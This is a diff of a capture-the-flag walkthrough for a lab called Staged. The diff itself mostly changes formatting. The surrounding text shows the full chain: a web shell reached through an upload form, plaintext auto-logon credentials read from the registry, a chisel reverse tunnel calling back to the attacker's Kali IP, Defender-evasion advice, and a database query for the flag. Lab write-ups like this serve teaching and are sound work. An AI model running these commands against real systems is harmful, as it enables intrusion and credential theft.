@@ -1,4 +1,4 @@
-# Hacksmarter Staged By Syntropy Security
+# Staged
 
 ## Executive Summary
 
@@ -49,20 +49,20 @@ nmap -sC -sV -p 80,443,3389,5985 web.hacksmarter
 
 **Output (Kali, trimmed to the port summary):**
 
-<pre>
+```
 80/tcp   open  http          Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3 PHP/8.0.30)
 443/tcp  open  ssl/http      Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3 PHP/8.0.30)
 3389/tcp open  ms-wbt-server Microsoft Terminal Services
 5985/tcp open  http          Microsoft HTTPAPI httpd 2.0
-</pre>
+```
 
 The scan identifies Windows Server 2022, an Apache/PHP stack, RDP, and WinRM. The site root is the default XAMPP dashboard. The application is one directory deeper.
 
 **Browser:** open `http://web.hacksmarter/hacksmarter/`. The page is titled File Upload and contains a file picker and one submit button. That is the entire application.
 
-![The File Upload app at http://web.hacksmarter/hacksmarter/](./screenshots/01-recon-web.png)
+![The File Upload app at http://web.hacksmarter/hacksmarter/](../.gitbook/assets/01-recon-web.png)
 
-*Browser: the whole application is one unauthenticated upload form.*
+_Browser: the whole application is one unauthenticated upload form._
 
 The directory contains `index.html`, `upload.php`, `shell.php`, and an `uploads/` folder. The upload handler is the entry point.
 
@@ -105,18 +105,17 @@ wcmd whoami
 
 **Output (Kali to web shell):**
 
-<pre>
+```
 ec2amaz-ibnmck4\j.smith
-</pre>
+```
 
-![wcmd whoami returning ec2amaz-ibnmck4\j.smith](./screenshots/02-webshell-rce.png)
+![wcmd whoami returning ec2amaz-ibnmck4\j.smith](../.gitbook/assets/02-webshell-rce.png)
 
-*Kali to web shell: code execution as j.smith, the Apache service account.*
+_Kali to web shell: code execution as j.smith, the Apache service account._
 
 We have command execution as `j.smith`, the account running XAMPP. It is not an administrator, but a service account with command execution can usually read more than it should.
 
-> [!WARNING]
-> Windows Defender is enabled on this host. Credential-dumping frameworks and potato-style privilege-escalation binaries are heavily signatured and will be quarantined when they touch disk. This walkthrough does not need them. The next credential is stored in the registry in plaintext, and built-in commands can read it.
+> \[!WARNING] Windows Defender is enabled on this host. Credential-dumping frameworks and potato-style privilege-escalation binaries are heavily signatured and will be quarantined when they touch disk. This walkthrough does not need them. The next credential is stored in the registry in plaintext, and built-in commands can read it.
 
 Auto-logon is configured on this host, and Windows stores those credentials under the Winlogon registry key. `reg query` is a signed Microsoft administrative utility asking a normal registry question, so there is nothing for Defender to signature.
 
@@ -129,10 +128,10 @@ wcmd 'reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v 
 
 **Output (Kali to web shell):**
 
-<pre>
+```
 HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon
     DefaultUserName    REG_SZ    p.richardson
-</pre>
+```
 
 **Kali to web shell:**
 
@@ -143,14 +142,14 @@ wcmd 'reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v 
 
 **Output (Kali to web shell):**
 
-<pre>
+```
 HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon
     DefaultPassword    REG_SZ    ^^CThacker66
-</pre>
+```
 
-![Two reg query commands returning p.richardson and ^^CThacker66](./screenshots/03-winlogon-creds.png)
+![Two reg query commands returning p.richardson and ^^CThacker66](../.gitbook/assets/03-winlogon-creds.png)
 
-*Kali to web shell: two built-in registry reads, no AV alerts, one plaintext password.*
+_Kali to web shell: two built-in registry reads, no AV alerts, one plaintext password._
 
 **Defender.** The workaround is to use the operating system's own tools. `reg.exe` and PowerShell are already on the box and already allowed to run; reading the Winlogon key looks like routine administration. Later we upload chisel, a Go tunneler with no known-bad signature. The chain stays living-off-the-land, so Defender never gets a binary worth flagging.
 
@@ -167,7 +166,7 @@ wcmd 'type C:\xampp\passwords.txt'
 
 **Output (Kali to web shell, trimmed):**
 
-<pre>
+```
 ### XAMPP Default Passwords ###
 
 1) MySQL (phpMyAdmin):
@@ -175,7 +174,7 @@ wcmd 'type C:\xampp\passwords.txt'
    User: root
    Password:
    (means no password!)
-</pre>
+```
 
 ## 4. Pivot
 
@@ -190,24 +189,24 @@ nmap -p 3306 sqlsrv.hacksmarter
 
 **Output (Kali):**
 
-<pre>
+```
 PORT     STATE    SERVICE
 3306/tcp filtered mysql
-</pre>
+```
 
 The host answers pings, but TCP 3306 is filtered. The web tier and the database tier sit on different segments, and the database only accepts connections from the web tier. That rules out a local port-forward from Kali: Kali cannot route to `sqlsrv.hacksmarter:3306`, so there is nothing for Kali to forward to. The Windows host is the only machine that can reach the database, which means the connection has to originate there.
 
 That is the case for a chisel reverse port-forward:
 
-- Kali runs `chisel server -p 8080 --reverse` and acts as the relay.
-- The Windows client dials out to `Kali:8080`, which is outbound traffic the web tier allows.
-- `R:13306:sqlsrv.hacksmarter:3306` asks the Kali server to listen on `127.0.0.1:13306` and pipe each connection back down the client's already-open session to `sqlsrv.hacksmarter:3306`.
+* Kali runs `chisel server -p 8080 --reverse` and acts as the relay.
+* The Windows client dials out to `Kali:8080`, which is outbound traffic the web tier allows.
+* `R:13306:sqlsrv.hacksmarter:3306` asks the Kali server to listen on `127.0.0.1:13306` and pipe each connection back down the client's already-open session to `sqlsrv.hacksmarter:3306`.
 
 In chisel syntax, `R:` is a remote listener. `L:` would listen on the client. The listener lives on Kali, but the dial happens on Windows.
 
-![Diagram of the chisel reverse tunnel: Windows dials out to Kali, then connects to MariaDB, while Kali listens on 127.0.0.1:13306](./screenshots/04-reverse-tunnel.png)
+![Diagram of the chisel reverse tunnel: Windows dials out to Kali, then connects to MariaDB, while Kali listens on 127.0.0.1:13306](../.gitbook/assets/04-reverse-tunnel.png)
 
-*Kali and the web tier: Windows originates both connections, and Kali only exposes a local listener.*
+_Kali and the web tier: Windows originates both connections, and Kali only exposes a local listener._
 
 ### Chisel Delivery
 
@@ -222,9 +221,9 @@ ip -4 -br addr show tun0
 
 **Output (Kali, yours will differ):**
 
-<pre>
+```
 tun0             UP             10.200.147.174/16
-</pre>
+```
 
 Everywhere `10.200.147.174` appears below, substitute your own `tun0` IP.
 
@@ -251,14 +250,13 @@ curl -s -F 'fileToUpload=@chisel.exe' http://web.hacksmarter/hacksmarter/upload.
 
 **Output (Kali):**
 
-<pre>
-The file chisel.exe has been successfully uploaded.&lt;br&gt;Access it here: /hacksmarter/uploads/chisel.exe
-</pre>
+```
+The file chisel.exe has been successfully uploaded.<br>Access it here: /hacksmarter/uploads/chisel.exe
+```
 
 It lands at `C:\xampp\htdocs\hacksmarter\uploads\chisel.exe`.
 
-> [!NOTE]
-> If you re-upload after a tunnel is already running, Windows will refuse to overwrite the executing `chisel.exe` and return `Failed to open stream: Resource temporarily unavailable`. Either skip the upload because the file is already in place, or kill the old client first with `wcmd 'taskkill /F /IM chisel.exe'`.
+> \[!NOTE] If you re-upload after a tunnel is already running, Windows will refuse to overwrite the executing `chisel.exe` and return `Failed to open stream: Resource temporarily unavailable`. Either skip the upload because the file is already in place, or kill the old client first with `wcmd 'taskkill /F /IM chisel.exe'`.
 
 ### Tunnel Setup
 
@@ -273,11 +271,11 @@ chisel server -p 8080 --reverse
 
 **Output (Kali, timestamps trimmed; your fingerprint will differ):**
 
-<pre>
+```
 server: Reverse tunnelling enabled
 server: Fingerprint 2Q3NW61K7q80lOXa+dKfvpvJFzhtsf7X5ZsK5fCpEpg=
 server: Listening on http://0.0.0.0:8080
-</pre>
+```
 
 From the terminal where `wcmd` is defined, launch the Windows client hidden in the background. stdout and stderr are redirected into `uploads/` so they can be read later.
 
@@ -299,9 +297,9 @@ ss -tlnp | grep 13306
 
 **Output (Kali):**
 
-<pre>
+```
 LISTEN 0      4096                             *:13306            *:*    users:(("chisel",pid=72224,fd=7))
-</pre>
+```
 
 **Kali to web shell:**
 
@@ -312,19 +310,18 @@ wcmd 'type C:\xampp\htdocs\hacksmarter\uploads\cerr.log'
 
 **Output (Kali to web shell):**
 
-<pre>
+```
 2026/12/21 21:58:23 client: Connecting to ws://10.200.147.174:8080
 2026/12/21 21:58:30 client: Connected (Latency 561.8983ms)
-</pre>
+```
 
-![ss showing chisel listening on 13306 and the Windows client log showing Connecting and Connected](./screenshots/05-tunnel-proof.png)
+![ss showing chisel listening on 13306 and the Windows client log showing Connecting and Connected](../.gitbook/assets/05-tunnel-proof.png)
 
-*Kali: both halves of the proof, a local listener on 13306 and a successful outbound dial from Windows.*
+_Kali: both halves of the proof, a local listener on 13306 and a successful outbound dial from Windows._
 
 If it is not listening, read `cerr.log` through the shell. A wrong `tun0` IP shows up immediately as a connection error.
 
-> [!TIP]
-> If chisel is blocked in your environment, the concept matters more than the binary: you need a tunnel where the target originates the connection. Sliver's SOCKS5 proxy (`socks5 start`) combined with `proxychains` is a common alternative. The rest of the chain does not change.
+> \[!TIP] If chisel is blocked in your environment, the concept matters more than the binary: you need a tunnel where the target originates the connection. Sliver's SOCKS5 proxy (`socks5 start`) combined with `proxychains` is a common alternative. The rest of the chain does not change.
 
 ## 5. Database
 
@@ -339,28 +336,28 @@ mysql --skip-ssl -h 127.0.0.1 -P 13306 -u p.richardson -p'^^CThacker66' -t -e 'S
 
 **Output (Kali, real token redacted):**
 
-<pre>
+```
 +----+-----------------+----------------------------------------+
 | id | key_name        | key_value                              |
 +----+-----------------+----------------------------------------+
-|  1 | admin_api_token | &lt;ADMIN_API_TOKEN_REDACTED&gt;             |
+|  1 | admin_api_token | <ADMIN_API_TOKEN_REDACTED>             |
 |  2 | system_status   | Operational                            |
 +----+-----------------+----------------------------------------+
-</pre>
+```
 
 The token is `admin_api_token = <ADMIN_API_TOKEN_REDACTED>`.
 
-![mysql -t output showing admin_api_token with the value redacted](./screenshots/06-mariadb-flag.png)
+![mysql -t output showing admin\_api\_token with the value redacted](../.gitbook/assets/06-mariadb-flag.png)
 
-*Kali: -t gives the aligned table, and the live token is redacted in this writeup.*
+_Kali: -t gives the aligned table, and the live token is redacted in this writeup._
 
 Two client flags matter here. `--skip-ssl` is required because modern MySQL clients negotiate TLS by default, and this MariaDB build does not offer it. Without the flag the query fails with:
 
 **Output (Kali, same query without `--skip-ssl`):**
 
-<pre>
+```
 ERROR 2026 (HY000): TLS/SSL error: SSL is required, but the server does not support it
-</pre>
+```
 
 `--skip-ssl` tells the client not to attempt TLS negotiation. On MySQL 8 clients the equivalent switch is `--ssl-mode=DISABLED`. The `-t` flag requests the ASCII table layout shown above. Without it, mysql returns tab-separated columns.
 
@@ -377,8 +374,7 @@ Manual mode taught you the map. Now for the speedrun.
 3. Reverse tunnel: uploads `chisel.exe` if needed, starts or reuses `chisel server -p 8080 --reverse`, launches the Windows client with `R:13306:sqlsrv.hacksmarter:3306`, and verifies `127.0.0.1:13306`.
 4. Database: queries `hacksmarter_db.final_config` through the tunnel and prints the live flag. The flag is never hardcoded; it is read from the database on every run.
 
-> [!IMPORTANT]
-> One chore before pressing go: update `/etc/hosts` yourself first. The script never edits it and never asks for `sudo`. Add the lab hostnames by hand using your session's IPs, as shown in section 1. If `web.hacksmarter` does not resolve, the script stops during preflight and prints the exact lines it needs. `web.hacksmarter` is required on Kali. `sqlsrv.hacksmarter` is resolved by the Windows client, so on Kali it is only a convenience for your own checks.
+> \[!IMPORTANT] One chore before pressing go: update `/etc/hosts` yourself first. The script never edits it and never asks for `sudo`. Add the lab hostnames by hand using your session's IPs, as shown in section 1. If `web.hacksmarter` does not resolve, the script stops during preflight and prints the exact lines it needs. `web.hacksmarter` is required on Kali. `sqlsrv.hacksmarter` is resolved by the Windows client, so on Kali it is only a convenience for your own checks.
 
 The script handles the tedious parts: chisel for Linux and the Windows client are downloaded automatically (v1.13.1) if missing. If PyMySQL is absent, it tries `pip install --user pymysql` and falls back to the `mysql` CLI. All you need is Kali with `curl`, `python3`, and the VPN up.
 
@@ -398,7 +394,7 @@ python3 boot2root.py --reset
 
 **Output (Kali, abridged, live flag redacted):**
 
-<pre>
+```
   Boot2root By SyntropySec.  |  HackSmarter Staged
   --------------------------------------------------------------------
 
@@ -412,20 +408,20 @@ python3 boot2root.py --reset
       - evidence      out/step2_creds.txt
 
 [3/4] Reverse tunnel (chisel)
-      - tunnel        127.0.0.1:13306 -&gt; sqlsrv.hacksmarter:3306  (via 10.200.147.174:8080)
+      - tunnel        127.0.0.1:13306 -> sqlsrv.hacksmarter:3306  (via 10.200.147.174:8080)
       - evidence      out/step3_tunnel.txt
 
 [4/4] Database - hacksmarter_db.final_config
-      - flag          &lt;ADMIN_API_TOKEN_REDACTED&gt;
+      - flag          <ADMIN_API_TOKEN_REDACTED>
       - evidence      out/step4_flag.txt
 
   +--------------------------------------------------------------+
   |                        FLAG CAPTURED                         |
   +--------------------------------------------------------------+
-  |                  &lt;ADMIN_API_TOKEN_REDACTED&gt;                  |
+  |                  <ADMIN_API_TOKEN_REDACTED>                  |
   +--------------------------------------------------------------+
   evidence: out/step4_flag.txt - gg, Staged is solved.
-</pre>
+```
 
 Each stage writes an evidence file under `out/`: `step1_recon.txt`, `step2_creds.txt`, `step3_tunnel.txt`, and `step4_flag.txt`. `out/` is gitignored, so the live flag stays on your machine. A stage is skipped whenever its output already exists, and `--reset` clears `out/` to replay everything from scratch.
 
